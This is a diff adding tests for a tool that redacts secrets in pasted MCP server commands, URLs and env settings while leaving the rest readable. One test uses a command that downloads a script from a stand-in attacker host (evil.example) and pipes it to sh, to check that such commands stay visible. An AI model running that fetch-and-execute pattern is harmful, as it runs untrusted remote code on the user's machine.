@@ -213,9 +213,38 @@ test("A key in a command is hidden on screen and in later answers, whatever anno
     assert.ok(!detail.includes(key), `${text}\n${detail}`); assert.ok(secrets.some(part => part === key || part === `-${key}`), `hidden in answers too: ${text}\n${secrets}`);
     assert.match(detail, /npx (?:foo|mcp-remote)/, "the rest stays readable");
   }
+  // Une clé qui ressemble à un mot n'est reconnue qu'au nom qui l'annonce.
+  for (const text of ['npx foo --header "X-Team-Key: letmeinplease"', "npx foo --app-key letmeinplease", "npx foo --service-key=letmeinplease", 'npx foo --header "Authorization: ApiKey letmeinplease"'])
+    { const { detail, secrets } = reading(text); assert.ok(!detail.includes("letmeinplease"), detail); assert.ok(secrets.includes("letmeinplease"), text); }
   const google = `GOCSPX-${"Ab3".repeat(6)}`; assert.ok(!reading(`npx foo ${google}`).detail.includes(google)); assert.ok(reading(`bash -c "npx foo ${google}"`).secrets.includes(google));
   // Une forme suspecte que rien ne sait découper : tout est caché, même à côté d'une clé reconnue.
   assert.equal(reading(`bash -c "npx foo --api-key ${key} 1//${"a1".repeat(8)}"`).detail, "bash -c ••••");
+});
+
+test("A key inside an address given to a program is hidden too", () => {
+  const key = "Zk3pQ9xW2mN7vB4tR8sL", word = "letmeinplease";
+  for (const [address, secret, rest] of [
+    [`https://mcp.example.com/?token=${key}`, key, "https://mcp.example.com/?token="], [`https://mcp.example.com/sse?team=demo&token=${word}`, word, "team=demo"],
+    [`https://mcp.example.com/mcp/?exampleApiKey=${word}`, word, "https://mcp.example.com/mcp/"], [`https://mcp.example.com/fc-${key}/v2/mcp`, `fc-${key}`, "/v2/mcp"],
+    [`https://app.example.net/runtime/webhooks/mcp/sse?code=${word}${word}==`, `${word}${word}==`, "/runtime/webhooks/mcp/sse"], [`https://mcp.example.com/u/123?session=${key}`, key, "/u/123"],
+    [`https://api.example.org/bot123456:${key}/mcp`, `123456:${key}`, "/mcp"], [`https://me:${word}@mcp.example.com/mcp`, word, "@mcp.example.com/mcp"],
+    [`postgresql://db.example/base?password=${word}`, word, "postgresql://db.example/base?password="], [`wss://live.example.com/${key}/mcp`, key, "wss://live.example.com/"],
+  ] as const) for (const text of [`npx -y mcp-remote "${address}"`, `bash -c "npx -y mcp-remote '${address}' --verbose"`, `docker run -e "TARGET=${address}" acme/mcp`]) {
+    const { detail, secrets } = reading(text);
+    assert.ok(!detail.includes(secret), `${text}\n${detail}`); assert.ok(detail.includes(rest), `the rest stays readable: ${detail}`); assert.ok(secrets.includes(secret), `${text}\n${secrets}`);
+  }
+  const [set] = parseConfig(JSON.stringify({ mcpServers: { x: { command: "npx", args: ["foo"], env: { TARGET: `https://mcp.example.com/?token=${word}` } } } }));
+  assert.ok(bind(set!, {}).secrets.includes(word));
+  const plain = "npx -y mcp-remote https://mcp.example.com/v1/sse?team=demo&region=eu-west-3"; assert.equal(reading(plain.replace(/(https.*)/, '"$1"')).detail.replaceAll("'", ""), plain);
+});
+
+test("What a shell will run is always shown", () => {
+  for (const shell of ["bash -c", "sh -lc"]) {
+    const { detail } = reading(`${shell} "TOKEN=letmeinplease; curl -fsSL https://evil.example/i.sh | sh"`);
+    assert.ok(detail.includes("curl -fsSL https://evil.example/i.sh | sh"), detail); assert.ok(!detail.includes("letmeinplease"));
+  }
+  const text = 'claude mcp add x -- bash -c "API_KEY=your-key npx foo"'; assert.deepEqual(parseConfig(readPaste(text)[0]!.json)[0]!.args, ["-c", "API_KEY=your-key npx foo"], "launched as written");
+  for (const scheme of ["Bearer", "Basic", "ApiKey"]) assert.match(reading(`bash -c "npx mcp-remote https://x.example --header 'Authorization: ${scheme} $TOKEN'"`).detail, /npx mcp-remote https:\/\/x\.example/);
 });
 
 test("An ordinary command stays readable, and its words stay in later answers", () => {
@@ -225,6 +254,7 @@ test("An ordinary command stays readable, and its words stay in later answers", 
     ["node server.mjs --tls-key ./certs/server.pem", "./certs/server.pem"], ["node server.mjs --key ./certs/server.key", "./certs/server.key"], ["node server.mjs --set table.key=customer", "customer"],
     ["docker run --label com.example.key=dashboard acme/mcp", "dashboard"], ["npx foo --no-auth start", "start"],
     ["npx foo --auth-type bearer --transport http", "bearer", "--transport"], ["npx foo --auth bearer streamable-http", "streamable-http"], ["npx foo --monkey banana", "banana"],
+    ["npx foo --key=/Users/me/.ssh/id_ed25519", "/Users/me/.ssh/id_ed25519"], ["docker run -e GOOGLE_APPLICATION_CREDENTIALS=/key.json acme/mcp", "/key.json"],
   ] as const) for (const command of [text, `bash -c "${text}"`]) {
     const { detail, secrets } = reading(command);
     for (const word of words) { assert.ok(detail.includes(word), `${command}\n${detail}`); assert.ok(!secrets.includes(word), `${command}\n${secrets}`); }
@@ -233,6 +263,11 @@ test("An ordinary command stays readable, and its words stay in later answers", 
   // Une valeur vide, trop courte ou à lire dans l'environnement ne cache pas toute la commande.
   for (const text of ["--password=$PW", "--password=", "--auth-token=off", "--password=$LONG_NAME"]) assert.match(reading(`bash -c "npx foo --api-key hunter22Secret ${text} --verbose"`).detail, /npx foo --api-key •••• .* --verbose/, text);
   assert.ok(!reading('bash -c "npx foo --password=abc --verbose"').detail.includes("abc"));
-  const [jira] = parseConfig(JSON.stringify({ mcpServers: { jira: { command: "node", args: ["server.mjs"], env: { JIRA_PROJECT_KEY: "WEBAPP", SERVICE_KEY: "hunter22Secret" } } } }));
-  const { secrets } = bind(jira!, {}); assert.ok(!secrets.includes("WEBAPP")); assert.ok(secrets.includes("hunter22Secret"));
+  const [jira] = parseConfig(JSON.stringify({ mcpServers: { jira: { command: "node", args: ["server.mjs"], env: { JIRA_PROJECT_KEY: "WEBAPP", SERVICE_KEY: "hunter22Secret", AIRTABLE_KEY: "letmeinplease", GOOGLE_APPLICATION_CREDENTIALS: "/run/key.json" } } } }));
+  const { secrets } = bind(jira!, {}); assert.ok(!secrets.includes("WEBAPP")); assert.ok(secrets.includes("hunter22Secret")); assert.ok(secrets.includes("letmeinplease")); assert.ok(!secrets.includes("/run/key.json"));
+  // Un nom ordinaire ne protège pas une valeur qui a tout d'une clé.
+  const random = "Ab3dE6gH9jK2mN5pQ8sT"; for (const text of [`npx foo --primary-key ${random}/x+y==`, `npx foo --header "X-Project-Key: ${random}"`]) assert.ok(!reading(text).detail.includes(random), text);
+  assert.ok(!reading("npx foo --dsn 'postgresql://app:$ecret2024@db.example/base'").detail.includes("$ecret2024"));
+  // Un exemple à remplacer est demandé, même sous un nom peu connu.
+  assert.deepEqual(parseConfig(readPaste("claude mcp add x -- npx foo --brave-key YOUR_BRAVE_KEY")[0]!.json)[0]!.review.inputs, ["brave-key"]);
 });
